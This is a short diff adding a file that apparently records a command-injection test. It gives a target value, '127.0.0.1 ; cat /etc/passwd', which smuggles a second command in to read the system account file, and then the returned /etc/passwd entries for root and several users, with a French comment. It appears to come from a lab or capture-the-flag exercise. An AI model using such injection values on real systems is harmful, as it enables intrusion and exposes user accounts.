@@ -1,0 +1,7 @@
+cible = 127.0.0.1 ; cat /etc/passwd   (comptes a shell /bin/bash)
+root:x:0:0:root:/root:/bin/bash
+alice:x:1000:1000::/home/alice:/bin/bash
+bob:x:1001:1001::/home/bob:/bin/bash
+carla:x:1002:1002::/home/carla:/bin/bash
+david:x:1003:1003::/home/david:/bin/bash
+webadmin:x:1004:1004::/home/webadmin:/bin/bash
